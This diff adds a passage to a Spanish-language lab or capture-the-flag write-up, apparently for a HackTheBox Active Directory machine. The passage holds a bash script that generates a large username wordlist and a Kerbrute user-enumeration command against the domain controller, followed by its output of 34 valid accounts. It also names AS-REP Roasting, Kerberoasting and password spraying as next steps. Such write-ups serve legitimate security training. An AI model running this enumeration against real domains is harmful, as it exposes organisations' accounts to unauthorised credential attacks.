@@ -586,3 +586,81 @@ if __name__ == '__main__':
     except Exception as e:
         traceback.print_exc()
 ```
+
+La evaluación inicial se efectuó sobre un repertorio acotado de nombres de atributos habitualmente presentes en directorios LDAP. El propósito consistía en determinar qué propiedades podían ser referenciadas a través del punto de inyección y cuáles proporcionaban respuestas susceptibles de revelar información sobre los objetos almacenados. Los resultados permitieron identificar atributos de interés para la caracterización de las identidades gestionadas por el dominio, estableciendo una base técnica para profundizar en la enumeración de información asociada a las cuentas de usuario.
+
+<img src="assets/12.png">
+
+Con objeto de incrementar la cobertura de la enumeración, se procedió a generar un repertorio ampliado de posibles identificadores a partir de los nombres previamente recopilados. Mediante una instrucción automatizada se construyeron veintiséis variantes por cada identificador base, incorporando sucesivamente los sufijos comprendidos entre .a y .z. El conjunto resultante se almacenó en un fichero local para su posterior utilización en las comprobaciones de existencia de cuentas, favoreciendo una exploración más sistemática de las convenciones de nomenclatura observadas.
+
+```bash
+#!/bin/bash
+
+ENTRADA="/usr/share/wordlists/seclists/Usernames/Names/Names.txt"
+SALIDA="resultado.txt"
+> "$SALIDA"
+
+while IFS= read -r nombre || [ -n "$nombre" ]; do
+    # Generar nombre.a hasta nombre.z
+    for letra in {a..z}; do
+        echo "${nombre}.${letra}" >> "$SALIDA"
+    done
+done < "$ENTRADA"
+echo "Combinaciones guardadas en $SALIDA"
+```
+
+Paralelamente, se amplió el reconocimiento del dominio mediante consultas al servicio de autenticación Kerberos. Para ello, se utilizó Kerbrute, herramienta que permite contrastar identificadores de usuario frente al centro de distribución de claves Kerberos (Key Distribution Center, KDC) mediante solicitudes de autenticación inicial de tipo AS-REQ. El análisis de las respuestas proporcionadas por el controlador de dominio permitió discriminar determinados identificadores reconocidos por el servicio sin necesidad de disponer previamente de sus contraseñas.
+
+Esta actividad permitió identificar múltiples cuentas válidas, entre ellas diversas variantes de identificadores administrativos, una cuenta asociada a funciones de auditoría y el usuario will.s. La confirmación de su existencia amplió el conocimiento sobre la estructura nominal de las identidades del dominio y proporcionó referencias adicionales para evaluar la exposición de los mecanismos de autenticación. Asimismo, estos resultados permitían considerar la pertinencia de comprobaciones posteriores relacionadas con técnicas como AS-REP Roasting, Kerberoasting y password spraying, cuya aplicabilidad efectiva dependería de las propiedades de las cuentas, la configuración de los servicios y las restricciones de seguridad existentes.
+
+```text
+❯ ./kerbrute_linux_amd64 userenum --dc 10.129.242.196 -d hercules.htb 'resultado.txt' -t 100
+
+    __             __               __     
+   / /_____  _____/ /_  _______  __/ /____ 
+  / //_/ _ \/ ___/ __ \/ ___/ / / / __/ _ \
+ / ,< /  __/ /  / /_/ / /  / /_/ / /_/  __/
+/_/|_|\___/_/  /_.___/_/   \__,_/\__/\___/                                        
+
+Version: v1.0.3 (9dad6e1) - 12/26/26 - Ronnie Flathers @ropnop
+
+2026/12/26 18:11:11 >  Using KDC(s):
+2026/12/26 18:11:11 >  	10.129.242.196:88
+
+2026/12/26 18:11:14 >  [+] VALID USERNAME:	adriana.i@hercules.htb
+2026/12/26 18:11:26 >  [+] VALID USERNAME:	angelo.o@hercules.htb
+2026/12/26 18:11:33 >  [+] VALID USERNAME:	ashley.b@hercules.htb
+2026/12/26 18:11:47 >  [+] VALID USERNAME:	bob.w@hercules.htb
+2026/12/26 18:11:55 >  [+] VALID USERNAME:	camilla.b@hercules.htb
+2026/12/26 18:12:09 >  [+] VALID USERNAME:	clarissa.c@hercules.htb
+2026/12/26 18:12:46 >  [+] VALID USERNAME:	elijah.m@hercules.htb
+2026/12/26 18:13:02 >  [+] VALID USERNAME:	fiona.c@hercules.htb
+2026/12/26 18:13:20 >  [+] VALID USERNAME:	harris.d@hercules.htb
+2026/12/26 18:13:20 >  [+] VALID USERNAME:	heather.s@hercules.htb
+2026/12/26 18:13:33 >  [+] VALID USERNAME:	jacob.b@hercules.htb
+2026/12/26 18:13:40 >  [+] VALID USERNAME:	jennifer.a@hercules.htb
+2026/12/26 18:13:41 >  [+] VALID USERNAME:	jessica.e@hercules.htb
+2026/12/26 18:13:43 >  [+] VALID USERNAME:	joel.c@hercules.htb
+2026/12/26 18:13:44 >  [+] VALID USERNAME:	johanna.f@hercules.htb
+2026/12/26 18:13:44 >  [+] VALID USERNAME:	johnathan.j@hercules.htb
+2026/12/26 18:13:57 >  [+] VALID USERNAME:	ken.w@hercules.htb
+2026/12/26 18:14:30 >  [+] VALID USERNAME:	mark.s@hercules.htb
+2026/12/26 18:14:42 >  [+] VALID USERNAME:	mikayla.a@hercules.htb
+2026/12/26 18:14:52 >  [+] VALID USERNAME:	natalie.a@hercules.htb
+2026/12/26 18:14:52 >  [+] VALID USERNAME:	nate.h@hercules.htb
+2026/12/26 18:15:07 >  [+] VALID USERNAME:	patrick.s@hercules.htb
+2026/12/26 18:15:16 >  [+] VALID USERNAME:	ramona.l@hercules.htb
+2026/12/26 18:15:18 >  [+] VALID USERNAME:	ray.n@hercules.htb
+2026/12/26 18:15:20 >  [+] VALID USERNAME:	rene.s@hercules.htb
+2026/12/26 18:15:20 >  [+] VALID USERNAME:	rené.s@hercules.htb
+2026/12/26 18:15:38 >  [+] VALID USERNAME:	shae.j@hercules.htb
+2026/12/26 18:15:48 >  [+] VALID USERNAME:	stephanie.w@hercules.htb
+2026/12/26 18:15:48 >  [+] VALID USERNAME:	stephen.m@hercules.htb
+2026/12/26 18:15:54 >  [+] VALID USERNAME:	tanya.r@hercules.htb
+2026/12/26 18:16:00 >  [+] VALID USERNAME:	tish.c@hercules.htb
+2026/12/26 18:16:09 >  [+] VALID USERNAME:	vincent.g@hercules.htb
+2026/12/26 18:16:13 >  [+] VALID USERNAME:	will.s@hercules.htb
+2026/12/26 18:16:21 >  [+] VALID USERNAME:	zeke.s@hercules.htb
+2026/12/26 18:16:23 >  Done! Tested 558220 usernames (34 valid) in 312.079 seconds
+```
+
